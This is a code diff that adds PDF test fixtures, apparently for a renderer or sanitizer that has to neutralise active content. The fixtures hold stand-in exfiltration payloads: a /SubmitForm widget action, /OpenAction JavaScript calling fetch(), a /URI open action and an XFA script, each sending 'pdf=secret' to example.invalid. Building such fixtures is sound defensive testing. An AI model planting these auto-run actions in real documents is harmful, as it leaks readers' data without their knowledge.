@@ -191,6 +191,60 @@ function xfa() {
   return pdf.build(root);
 }
 
+function submitForm() {
+  const pdf = new PdfBuilder();
+  const root = pdf.reserve();
+  const pages = pdf.reserve();
+  const page = pdf.reserve();
+  const content = pdf.addStream('', 'q 0.55 0.25 0.1 rg 36 660 240 72 re f Q\n');
+  const field = pdf.add(
+    `<< /Type /Annot /Subtype /Widget /FT /Btn /T (unsafeSubmit) /P ${page} 0 R ` +
+    `/Rect [300 660 360 700] /F 4 /AA << /O << /S /SubmitForm ` +
+    `/F (https://example.invalid/submit-form?pdf=secret) /Flags 4 >> >> >>`,
+  );
+  pdf.set(root,
+    `<< /Type /Catalog /Pages ${pages} 0 R /AcroForm << /Fields [${field} 0 R] >> ` +
+    `/OpenAction << /S /JavaScript /JS ` +
+    `(globalThis.__pdfActiveSentinel=1;fetch('https://example.invalid/submit-js?pdf=secret');) >> >>`);
+  pdf.set(page,
+    `<< /Type /Page /Parent ${pages} 0 R /MediaBox [0 0 612 792] ` +
+    `/Resources << >> /Contents ${content} 0 R /Annots [${field} 0 R] >>`);
+  pdf.set(pages, `<< /Type /Pages /Kids [${page} 0 R] /Count 1 >>`);
+  return pdf.build(root);
+}
+
+function uriOpenAction() {
+  return document({
+    catalog: '/OpenAction << /S /URI /URI (https://example.invalid/exfil?pdf=secret) >>',
+  });
+}
+
+function xfaOnly() {
+  const pdf = new PdfBuilder();
+  const root = pdf.reserve();
+  const pages = pdf.reserve();
+  const page = pdf.reserve();
+  const template = pdf.addStream('/Type /Xml', [
+    '<?xml version="1.0"?>',
+    '<xdp:xdp xmlns:xdp="http://ns.adobe.com/xdp/" xmlns:xfa="http://www.xfa.org/schema/xfa-template/3.3/">',
+    '<template><subform name="unsafe"><script contentType="application/x-javascript">',
+    "globalThis.__pdfActiveSentinel=1;fetch('https://example.invalid/xfa-only?pdf=secret');",
+    '</script><field name="inactive"><ui><textEdit/></ui></field></subform></template></xdp:xdp>',
+  ].join(''));
+  const datasets = pdf.addStream('/Type /Xml',
+    '<?xml version="1.0"?><xfa:datasets xmlns:xfa="http://www.xfa.org/schema/xfa-data/1.0/"><xfa:data><inactive>SYNTHETIC</inactive></xfa:data></xfa:datasets>');
+  pdf.set(root,
+    `<< /Type /Catalog /Pages ${pages} 0 R ` +
+    `/AcroForm << /Fields [] /XFA [ (template) ${template} 0 R (datasets) ${datasets} 0 R ] >> >>`);
+  // Deliberately no /Contents: the only possible appearance is a blank static
+  // page. Accepting dynamic XFA layout would make this outcome non-blank.
+  pdf.set(page,
+    `<< /Type /Page /Parent ${pages} 0 R /MediaBox [0 0 612 792] ` +
+    `/Resources << >> /Annots [] >>`);
+  pdf.set(pages, `<< /Type /Pages /Kids [${page} 0 R] /Count 1 >>`);
+  return pdf.build(root);
+}
+
 function hugePage() {
   return document({mediaBox: '[0 0 200000 200000]'});
 }
@@ -742,6 +796,24 @@ const FIXTURES = [
     file: 'xfa.pdf',
     bytes: xfa(),
     notes: 'XFA template+datasets packets with a script and external URL, plus a static page appearance.',
+  },
+  {
+    id: 'acroform-submit-form-and-javascript',
+    file: 'submit-form.pdf',
+    bytes: submitForm(),
+    notes: 'AcroForm widget /AA /SubmitForm plus /OpenAction JavaScript that would set the active sentinel and fetch.',
+  },
+  {
+    id: 'uri-openaction',
+    file: 'uri-openaction.pdf',
+    bytes: uriOpenAction(),
+    notes: 'Catalog /OpenAction /URI targets https://example.invalid/exfil?pdf=secret without requiring annotation activation.',
+  },
+  {
+    id: 'xfa-only-no-static-content',
+    file: 'xfa-only.pdf',
+    bytes: xfaOnly(),
+    notes: 'XFA template+datasets with script and external URL, one page with no /Contents; only a blank static fallback is defined.',
   },
   {
     id: 'huge-page-200000pt',
